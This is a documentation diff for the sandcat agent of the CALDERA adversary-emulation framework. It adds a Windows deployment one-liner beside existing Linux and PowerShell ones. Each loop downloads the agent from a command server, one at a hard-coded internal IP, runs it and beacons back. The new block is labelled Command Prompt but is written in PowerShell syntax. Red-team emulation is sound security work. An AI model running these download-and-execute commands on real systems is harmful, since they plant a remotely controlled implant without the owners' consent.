@@ -16,11 +16,15 @@ while true; do curl -sk -X POST -H 'file:sandcat.go' -H 'platform:darwin' http:/
 while true; do curl -sk -X POST -H 'file:sandcat.go' -H 'platform:linux' http://localhost:8888/file/download > /tmp/sandcat-linux && chmod +x /tmp/sandcat-linux && /tmp/sandcat-linux -server http://localhost:8888 -group my_group; sleep 60; done
 ```
 
-**Windows**:
+**Windows / PowerShell**:
 ```
 while($true) {$url="http://localhost:8888/file/download";$wc=New-Object System.Net.WebClient;$wc.Headers.add("platform","windows");$wc.Headers.add("file","sandcat.go");$output="C:\Users\Public\sandcat.exe";$wc.DownloadFile($url,$output);C:\Users\Public\sandcat.exe -server http://localhost:8888 -group my_group; sleep 60}
 ```
 
+**Windows / Command Prompt**:
+```
+while($true) {$url="http://10.15.224.61:8888/file/download";$wc=New-Object System.Net.WebClient;$wc.Headers.add("platform","windows");$wc.Headers.add("file","sandcat.go");$output="C:\Users\Public\sandcat.exe";$wc.DownloadFile($url,$output);cmd.exe /c C:\Users\Public\sandcat.exe -server http://10.15.224.61:8888 -group my_group -executor cmd; sleep 60}
+```
 Once the agent is running, it should show log messages when it beacons into CALDERA.
 
 ## Options
